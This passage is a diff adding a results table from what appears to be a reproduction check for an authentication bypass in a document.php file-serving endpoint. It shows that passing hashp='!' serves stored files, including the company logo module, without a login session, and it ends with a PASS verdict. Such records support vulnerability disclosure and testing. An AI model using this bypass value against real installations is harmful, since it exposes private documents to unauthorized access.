@@ -1,0 +1,9 @@
+  kind     check                                         observed    expected    verdict
+  --------------------------------------------------------------------------------------
+  control  GET / (app alive)                             HTTP 200    HTTP 200    OK     
+  control  GET document.php without hashp (login page)   login page  login page  OK     
+  exploit  GET document.php with hashp='!' (bypass)      served      served      OK     
+  exploit  response contains the file's content          yes         yes         OK     
+  exploit  modulepart=companylogo is readable too        served      served      OK     
+  control  traversal outside documents/ is NOT possible  blocked     blocked     OK     
+REPRO_VERDICT: PASS hashp='!' served documents/mycompany/poc_sentinel.txt without a session, while the same request without hashp shows the login page
